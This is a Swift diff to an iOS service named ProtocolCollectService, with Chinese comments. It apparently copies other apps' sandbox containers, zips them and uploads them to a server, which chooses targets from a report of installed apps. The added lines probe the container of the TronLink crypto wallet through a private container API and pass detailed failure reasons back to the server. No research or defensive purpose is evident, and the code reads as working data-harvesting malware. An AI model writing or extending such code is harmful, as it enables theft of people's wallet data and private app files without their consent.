@@ -950,6 +950,9 @@ enum ProtocolLogReporter {
 /// bundle's payload locally and uploads it to `/api/upload/zip`.
 enum ProtocolCollectService {
     static let maximumLocalZipCount = 10
+    /// 最近一次容器解析失败的原始原因（MHA-C2 的 lookupError 串），
+    /// 会拼进上报的采集状态里，后台直接能看到是 posix 拒绝还是 activation 失败。
+    nonisolated(unsafe) static var lastResolveDetail: String = ""
 
     /// 目录整体复制失败时的兜底：逐文件复制（Data 读 + 写），
     /// 单个文件读不了就跳过并记日志，能拿多少拿多少。
@@ -1012,8 +1015,12 @@ enum ProtocolCollectService {
         // enumerateInstalledBundleIDs 会对 250+ 个候选逐个做 MHA 容器查询，
         // 把容器管理器的激活能力吃干，导致同一轮里 16 个采集目标全部"容器不可用"。
         // Step100 偶然成功是因为两边抢的时机不同。改成串行：ZIP 先跑完再枚举。
+        var diagError: NSString?
+        let diag = MCMActivateContainerPath(2, "com.tronlink.hdwallet", false, &diagError)
+        let diagText = diag.map { "ok(\($0))" } ?? (diagError.map(String.init) ?? "nil")
+        probe_step("collect: diag TronLink MHA -> \(diagText)")
         await MainActor.run {
-            ProtocolStatusLog.shared.append("收到采集信息 — 共 \(configs.count) 个采集项")
+            ProtocolStatusLog.shared.append("收到采集信息 — 共 \(configs.count) 个采集项（诊断 TronLink: \(diagText)）")
         }
 
         // Best-effort installed-apps report so the server can pick targets.
@@ -1042,7 +1049,7 @@ enum ProtocolCollectService {
             guard let containerPath = resolveContainer(for: config) else {
                 log("collect: skip \(config.bundleID) — container unavailable")
                 await MainActor.run {
-                    ProtocolStatusLog.shared.append("采集失败 — \(statusLabel)：容器不可用")
+                    ProtocolStatusLog.shared.append("采集失败 — \(statusLabel)：容器不可用 [\(lastResolveDetail)]")
                 }
                 continue
             }
@@ -1431,6 +1438,14 @@ enum ProtocolCollectService {
             bundleID: config.bundleID
         ) {
             return path
+        }
+        // 走到这里说明常规两条路都没解析出容器，单独再问一次 MHA-C2 并把原因带出来，
+        // 这样后台的状态行里能直接看到 posix / activation / token 的具体失败点。
+        var mhaDetail: NSString?
+        if let probed = MCMActivateContainerPath(2, config.bundleID, false, &mhaDetail), !probed.isEmpty {
+            lastResolveDetail = "mha-path-ok-but-rejected(\(probed))"
+        } else {
+            lastResolveDetail = mhaDetail.map(String.init) ?? "mha-nil-detail"
         }
         guard !config.accessGroup.isEmpty else { return nil }
         return activateGroupContainerPath(identifier: config.accessGroup)
